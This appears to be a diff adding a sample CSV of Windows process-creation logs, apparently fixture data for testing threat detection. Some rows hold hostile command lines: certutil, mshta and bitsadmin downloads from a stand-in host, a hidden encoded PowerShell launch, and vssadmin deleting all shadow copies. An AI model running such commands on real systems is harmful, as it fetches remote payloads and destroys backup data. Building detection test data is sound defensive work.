@@ -1,0 +1,9 @@
+time,host,user,parent_image,image,command_line
+2026-01-05T09:00:01Z,WS01,alice,C:\Windows\explorer.exe,C:\Windows\System32\notepad.exe,notepad.exe notes.txt
+2026-01-05T09:02:10Z,WS01,alice,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,C:\Windows\System32\cmd.exe,cmd.exe /c whoami
+2026-01-05T09:02:15Z,WS01,alice,C:\Windows\System32\cmd.exe,C:\Windows\System32\certutil.exe,certutil.exe -urlcache -split -f http://203.0.113.9/a.txt C:\Users\alice\AppData\Local\Temp\a.txt
+2026-01-05T09:03:00Z,WS01,alice,C:\Windows\System32\cmd.exe,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -nop -w hidden -enc VwByAGkAdABlAC0ASABvAHMAdAAgAGgAaQA=
+2026-01-05T09:04:00Z,WS01,alice,C:\Windows\explorer.exe,C:\Windows\System32\mshta.exe,mshta.exe http://203.0.113.9/x.hta
+2026-01-05T09:05:00Z,SRV01,svc-backup,C:\Windows\System32\services.exe,C:\Windows\System32\vssadmin.exe,vssadmin.exe delete shadows /all /quiet
+2026-01-05T09:06:00Z,SRV01,admin,C:\Windows\explorer.exe,C:\Windows\System32\certutil.exe,certutil.exe -hashfile C:\tools\setup.exe SHA256
+2026-01-05T09:07:00Z,WS02,bob,C:\Windows\explorer.exe,C:\Windows\System32\bitsadmin.exe,bitsadmin /transfer j /download /priority normal http://203.0.113.9/p.exe C:\Users\Public\p.exe
